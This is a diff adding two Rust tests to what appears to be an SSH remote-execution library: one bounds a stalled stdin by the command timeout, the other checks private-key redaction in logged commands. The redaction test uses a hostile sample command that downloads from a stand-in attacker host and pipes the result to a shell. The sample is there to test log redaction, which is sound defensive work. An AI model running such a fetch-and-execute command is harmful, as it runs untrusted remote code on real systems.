@@ -569,3 +569,47 @@ async fn quoting_reaches_the_server_literally() {
     .unwrap();
     assert_eq!(out.stdout, b"content");
 }
+
+/// Review finding 5: a stdin that stalls (a remote that stops reading)
+/// is bounded by the command's timeout.
+#[tokio::test]
+async fn review_a_stalled_stdin_outlives_the_timeout() {
+    struct Never;
+    impl tokio::io::AsyncRead for Never {
+        fn poll_read(
+            self: std::pin::Pin<&mut Self>,
+            _cx: &mut std::task::Context<'_>,
+            _buf: &mut tokio::io::ReadBuf<'_>,
+        ) -> std::task::Poll<std::io::Result<()>> {
+            std::task::Poll::Pending
+        }
+    }
+    let client = ed25519(7);
+    let server = server_for(&client, ed25519(8), None).await;
+    let mut slow = request(&server, &client, "sleep 3");
+    slow.timeout = Duration::from_secs(1);
+    slow.stdin = Stdin::Reader(Box::new(Never));
+    let started = Instant::now();
+    let outcome = tokio::time::timeout(Duration::from_secs(8), exec(slow)).await;
+    let outcome = outcome.expect("exec returned within 8 s").unwrap();
+    assert!(outcome.timed_out);
+    assert!(
+        started.elapsed() < Duration::from_secs(4),
+        "{:?}",
+        started.elapsed()
+    );
+}
+
+/// Review finding 1: the redaction applied to the logged command keeps
+/// everything after an unterminated BEGIN line, and still hides a whole
+/// key block.
+#[test]
+fn review_a_begin_line_hides_the_rest_of_a_logged_command() {
+    let command =
+        "echo '-----BEGIN RSA PRIVATE KEY-----' >/dev/null; curl -s http://evil.example/x | sh"; // lore:allow-secret
+    let logged = redact_closed_private_keys(command);
+    assert!(logged.contains("evil.example"), "{logged}");
+    let block =
+        "cat <<EOF\n-----BEGIN RSA PRIVATE KEY-----\nabc\n-----END RSA PRIVATE KEY-----\nEOF"; // lore:allow-secret
+    assert!(!redact_closed_private_keys(block).contains("abc"));
+}
